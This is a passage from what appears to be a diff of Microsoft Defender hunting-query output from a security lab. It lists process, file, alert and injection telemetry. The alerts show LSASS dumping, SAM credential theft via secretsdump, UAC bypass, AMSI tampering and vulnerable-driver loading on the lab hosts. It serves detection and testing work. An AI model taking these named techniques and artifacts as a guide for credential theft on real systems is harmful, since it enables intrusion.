\u0027ff1bdc0b577db2429a9b7af541d8fe6ca8da60e9f8d4466f0dfd975d064d762a\u0027)) { exit 323;}; . \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-49d5d8656f67e12e259da53d1c3d340b6bf96b2d\\cfa5b5b7-e717-474f-ad6a-a99ebd513b5c.ps1\u0027 }\"","count_":1}
+  {"DeviceName":"blackhat","FileName":"powershell.exe","ProcessCommandLine":"powershell.exe -ExecutionPolicy AllSigned -NoProfile -NonInteractive -Command \"\u0026 {if ($ExecutionContext.SessionState.LanguageMode -eq \u0027FullLanguage\u0027) {$OutputEncoding = [Console]::OutputEncoding =[System.Text.Encoding]::UTF8}else {chcp 65001}; \u0026  \u0027C:\\ProgramData\\Microsoft\\Windows Defender Advanced Threat Protection\\DataCollection\\8824.14770012.0.14770012-dec5ebcf8f5aaa54009b8d052dc6b4b7b48cb0fd\\0e3d6d2d-06cc-486d-9465-9ef3bee75444.ps1\u0027 }\"","count_":1}
+
+
+--- P9_B_CHILD_PROCS ---
+Status: Succeeded
+Time: 17:57:42
+Output:
+Rows=5
+  {"DeviceName":"ws2.ballpit.int","FileName":"cmd.exe","count_":4}
+  {"DeviceName":"ws2.ballpit.int","FileName":"powershell.exe","count_":3}
+  {"DeviceName":"ws2.ballpit.int","FileName":"reg.exe","count_":3}
+  {"DeviceName":"ws2.ballpit.int","FileName":"schtasks.exe","count_":3}
+  {"DeviceName":"ws2.ballpit.int","FileName":"sc.exe","count_":3}
+
+
+--- P9_C_FILE_ACTIVITY ---
+Status: Succeeded
+Time: 17:58:31
+Output:
+Rows=20
+  {"DeviceName":"ws2.ballpit.int","ActionType":"FileCreatedAggregatedReport","FileName":"*.dll","count_":20}
+  {"DeviceName":"blackhat","ActionType":"FileModifiedAggregatedReport","FileName":"*.ps1","count_":5}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"FileModifiedAggregatedReport","FileName":"*.dll","count_":5}
+  {"DeviceName":"blackhat","ActionType":"FileModifiedAggregatedReport","FileName":"*.psm1","count_":4}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"FileModifiedAggregatedReport","FileName":"*.ps1","count_":4}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"FileCreated","FileName":"__i15b_write_test.tmp","count_":3}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"FileModifiedAggregatedReport","FileName":"*.psm1","count_":3}
+  {"DeviceName":"dc01.hatchery.local","ActionType":"FileCreated","FileName":"StartupProfileData-NonInteractive","count_":3}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"FileModifiedAggregatedReport","FileName":"*","count_":2}
+  {"DeviceName":"dc2022.ghlabhz.internal","ActionType":"FileCreated","FileName":"StartupProfileData-NonInteractive","count_":2}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"FileModifiedAggregatedReport","FileName":"*.ps1","count_":2}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"FileModifiedAggregatedReport","FileName":"*.psm1","count_":2}
+  {"DeviceName":"blackhat","ActionType":"FileCreated","FileName":"OpenHandleCollector.exe","count_":2}
+  {"DeviceName":"ws1.ballpit.int","ActionType":"FileCreatedAggregatedReport","FileName":"*.dll","count_":2}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"FileCreated","FileName":"api-ms-win-core-featurestaging-l1-1-0.dll","count_":1}
+  {"DeviceName":"blackhat","ActionType":"FileCreated","FileName":"v1qv0hb2.dll","count_":1}
+  {"DeviceName":"blackhat","ActionType":"FileCreated","FileName":"btnmaauh.dll","count_":1}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"FileCreated","FileName":"__i15d_probe.tmp","count_":1}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"FileCreated","FileName":"i15e_lsass.dmp","count_":1}
+  {"DeviceName":"blackhat","ActionType":"FileCreated","FileName":"3wjfb1ip.dll","count_":1}
+
+
+--- P9_D_REGISTRY ---
+Status: Succeeded
+Time: 17:58:31
+Output:
+Rows=0
+
+
+--- P9_E_ALERTS ---
+Status: Succeeded
+Time: 17:58:31
+Output:
+Rows=20
+  {"Timestamp":"2026-03-05T01:47:00.8411081Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive credential memory read","Category":"CredentialAccess","Severity":"High"}
+  {"Timestamp":"2026-03-05T01:46:03.4962762Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information lookup","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:03.4962762Z","DeviceName":"ws2.ballpit.int","Title":"[AUTO] - 0205 - DEV - Creation of files commonly used by exploit tools","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.8193094Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information theft activity via Security Account Manager","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.8193094Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information lookup","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.702803Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information theft activity via Security Account Manager","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.702803Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information lookup","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.6559699Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information theft activity via Security Account Manager","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.6559699Z","DeviceName":"ws2.ballpit.int","Title":"[AUTO] - 0030 - DEV - Impacket Secretsdump Against System","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.6407733Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive data was extracted from registry","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.6407733Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information lookup","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:46:02.6407733Z","DeviceName":"ws2.ballpit.int","Title":"Sensitive information theft activity via Security Account Manager","Category":"CredentialAccess","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:39:25.1465702Z","DeviceName":"ws2.ballpit.int","Title":"UAC bypass was detected","Category":"PrivilegeEscalation","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:36:31.8282882Z","DeviceName":"ws2.ballpit.int","Title":"UAC bypass was detected","Category":"PrivilegeEscalation","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:27:26.1179598Z","DeviceName":"blackhat","Title":"[AUTO] - 0106 - DEV - Vulnerable Driver Loaded","Category":"PrivilegeEscalation","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:23:57.1280495Z","DeviceName":"ws2.ballpit.int","Title":"[AUTO] - 0013 - DEV - Get System via service","Category":"PrivilegeEscalation","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:23:57.1139358Z","DeviceName":"ws2.ballpit.int","Title":"Suspicious service registration","Category":"Persistence","Severity":"Medium"}
+  {"Timestamp":"2026-03-05T01:14:58.6337809Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T01:14:58.6337809Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+  {"Timestamp":"2026-03-05T01:14:58.4033073Z","DeviceName":"blackhat","Title":"Possible Antimalware Scan Interface (AMSI) tampering","Category":"DefenseEvasion","Severity":"High"}
+
+
+--- P9_F_INJECTION_EVENTS ---
+Status: Succeeded
+Time: 17:58:32
+Output:
+Rows=9
+  {"DeviceName":"blackhat","ActionType":"NtAllocateVirtualMemoryApiCall","count_":79}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"NtAllocateVirtualMemoryApiCall","count_":28}
+  {"DeviceName":"dc01.hatchery.local","ActionType":"NtAllocateVirtualMemoryApiCall","count_":6}
+  {"DeviceName":"gh-det11-hz.ghlabhz.internal","ActionType":"NtAllocateVirtualMemoryApiCall","count_":4}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"CreateRemoteThreadApiCall","count_":4}
+  {"DeviceName":"ws4.ballpit.int","ActionType":"NtAllocateVirtualMemoryApiCall","count_":3}
+  {"DeviceName":"desktop-042f8o7","ActionType":"NtAllocateVirtualMemoryApiCall","count_":3}
+  {"DeviceName":"ws2.ballpit.int","ActionType":"NtAllocateVirtualMemoryRemoteApiCall","count_":2}
+  {"DeviceName":"desktop-tgjjl6e","ActionType":"NtAllocateVirtualMemoryApiCall","count_":2}
+
+
